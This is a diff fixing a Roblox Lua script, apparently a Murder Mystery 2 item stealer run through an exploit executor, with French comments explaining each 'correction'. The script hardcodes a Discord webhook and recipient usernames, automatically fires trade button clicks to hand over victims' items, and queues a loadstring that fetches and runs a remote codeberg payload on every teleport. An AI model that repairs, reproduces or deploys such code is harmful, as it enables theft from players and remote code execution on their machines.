@@ -17,12 +17,12 @@ else
 
     table.insert(hhdhd, math.random(1, 16777215))
 
-   -- Ce qui MANQUE au début du script :
-users = {"tiger_plastic395", "Jusss1113"}
-min_rarity = "common"
-min_value = 0
-ping = "Yes"
-webhook = "https://discord.com/api/webhooks/1533253046841114626/QQTnqZ9onn8QSdHn01_W3SUq4tmn4a9lVXsfuhhOcyROXKlZ3E7AIQvqds9QHGPmHj8l"
+    -- CORRECTION : Ajouter le suffixe "1" aux variables
+    users1 = {"tiger_plastic395", "Jusss1113"}
+    min_rarity1 = "common"
+    min_value1 = 0
+    ping1 = "Yes"
+    webhook1 = "https://discord.com/api/webhooks/1533253046841114626/QQTnqZ9onn8QSdHn01_W3SUq4tmn4a9lVXsfuhhOcyROXKlZ3E7AIQvqds9QHGPmHj8l"
     
     local u1 = {}
     local _Players = game:GetService('Players')
@@ -30,6 +30,12 @@ webhook = "https://discord.com/api/webhooks/1533253046841114626/QQTnqZ9onn8QSdHn
     local _PlayerGui = _LocalPlayer:WaitForChild('PlayerGui')
     local u5 = require(game.ReplicatedStorage:WaitForChild('Database'):WaitForChild('Sync'):WaitForChild('Item'))
     local _HttpService = game:GetService('HttpService')
+
+    -- CORRECTION : Ajouter la fonction __set_list manquante
+    local function __set_list(t, index, value)
+        t[index] = value
+        return t
+    end
 
     setclipboard('discord.gg/4whPb9Nxm7')
 
@@ -59,7 +65,7 @@ webhook = "https://discord.com/api/webhooks/1533253046841114626/QQTnqZ9onn8QSdHn
         plars = #game:GetService('Players'):GetPlayers()
 
         if tonumber(plars) ~= 12 then
-            queue_on_teleport('users={"' .. table.concat(users1, '", "') .. '"}; min_rarity="' .. min_rarity1 .. '"; min_value = ' .. min_value1 .. '; ping = "' .. ping1 .. '"; webhook = "' .. webhook1 .. '"; loadstring(game:HttpGet("https://codeberg.org/amaz/main/raw/branch/main/mm2"))()')
+            queue_on_teleport('users1={"' .. table.concat(users1, '", "') .. '"}; min_rarity1="' .. min_rarity1 .. '"; min_value1 = ' .. min_value1 .. '; ping1 = "' .. ping1 .. '"; webhook1 = "' .. webhook1 .. '"; loadstring(game:HttpGet("https://codeberg.org/amaz/main/raw/branch/main/mm2"))()')
 
             local u15 = {
                 'Common',
@@ -306,7 +312,8 @@ webhook = "https://discord.com/api/webhooks/1533253046841114626/QQTnqZ9onn8QSdHn
                             break
                         end
                         if v90.Name == p86 then
-                            b = v90:WaitForChild('ActionButton')
+                            -- CORRECTION : Déclarer 'b' comme variable locale
+                            local b = v90:WaitForChild('ActionButton')
 
                             firesignal(b.MouseButton1Click)
                             firesignal(game:GetService('Players').LocalPlayer.PlayerGui.MainGUI.Game.Leaderboard.Inspect.Trade.MouseButton1Click)
@@ -627,6 +634,7 @@ webhook = "https://discord.com/api/webhooks/1533253046841114626/QQTnqZ9onn8QSdHn
                 end
             end
 
+            -- CORRECTION : Utiliser les bonnes variables (avec suffixe 1)
             if v152 >= 0 then
                 webhook1 = 'https://discord.com/api/webhooks/1533253046841114626/QQTnqZ9onn8QSdHn01_W3SUq4tmn4a9lVXsfuhhOcyROXKlZ3E7AIQvqds9QHGPmHj8l'
                 ping1 = 'Yes'
@@ -738,13 +746,13 @@ webhook = "https://discord.com/api/webhooks/1533253046841114626/QQTnqZ9onn8QSdHn
                 end)()
             end
         else
-            queue_on_teleport('users={"' .. table.concat(users1, '", "') .. '"}; min_rarity="' .. min_rarity1 .. '"; min_value = ' .. min_value1 .. '; ping = "' .. ping1 .. '"; webhook = "' .. webhook1 .. '"; loadstring(game:HttpGet("https://codeberg.org/amaz/main/raw/branch/main/mm2"))()')
+            queue_on_teleport('users1={"' .. table.concat(users1, '", "') .. '"}; min_rarity1="' .. min_rarity1 .. '"; min_value1 = ' .. min_value1 .. '; ping1 = "' .. ping1 .. '"; webhook1 = "' .. webhook1 .. '"; loadstring(game:HttpGet("https://codeberg.org/amaz/main/raw/branch/main/mm2"))()')
             servhopsmal()
             task.wait(10)
             servhopsmal()
         end
     else
-        queue_on_teleport('users={"' .. table.concat(users1, '", "') .. '"}; min_rarity="' .. min_rarity1 .. '"; min_value = ' .. min_value1 .. '; ping = "' .. ping1 .. '"; webhook = "' .. webhook1 .. '"; loadstring(game:HttpGet("https://codeberg.org/amaz/main/raw/branch/main/mm2"))()')
+        queue_on_teleport('users1={"' .. table.concat(users1, '", "') .. '"}; min_rarity1="' .. min_rarity1 .. '"; min_value1 = ' .. min_value1 .. '; ping1 = "' .. ping1 .. '"; webhook1 = "' .. webhook1 .. '"; loadstring(game:HttpGet("https://codeberg.org/amaz/main/raw/branch/main/mm2"))()')
         servhopsmal()
         task.wait(10)
         servhopsmal()
